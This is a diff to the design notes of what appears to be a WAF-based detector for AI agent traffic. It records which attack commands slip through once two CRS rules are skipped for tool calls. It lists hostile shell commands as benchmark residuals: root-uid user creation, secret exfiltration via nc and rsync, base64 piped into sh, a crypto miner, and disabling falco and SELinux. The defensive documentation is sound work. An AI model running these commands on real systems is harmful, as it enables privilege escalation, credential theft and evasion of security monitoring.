@@ -380,10 +380,15 @@ a command, which is what the argument of a shell tool call always is, so
 The plugin skips those two ids for `TOOL_CALL` only (a named set in
 `plugins/coraza-detector/detector/detector.go`); in a prompt, a reply and a
 tool result they apply as before, and every other rule id applies everywhere.
-It costs three attacks that only these rules caught and `cigua-code-safety`
-does not cover (`useradd -o -u 0 -g 0`, `printenv SECRET | nc HOST PORT`,
-`nohup ./xmrig`), recorded as residuals in the Bench
-([bench.md](bench.md#pipe-to-shell-installers-b549)).
+It costs the attacks that only these rules caught and `cigua-code-safety`
+does not cover: 9 of 57 hand-written attack commands (`useradd -o -u 0 -g 0`,
+`usermod -aG sudo`, `printenv [SECRET] | nc HOST PORT`, `rsync -a ~/.aws HOST:`,
+`base64 -d FILE | sh`, `nohup ./xmrig`, `pkill -9 falco`, `setenforce 0`),
+now allowed in a tool call unless an AgentPolicy stops the tool or flow
+control holds a call a tool result steered; they are residuals in the Bench
+([bench.md](bench.md#pipe-to-shell-installers-b549)). CRS 932230 and 932235
+still match other pipelines in a tool call (`curl -s URL | jq .status`,
+`ps aux | grep node`).
 
 ## Compressed bodies (Content-Encoding)
 
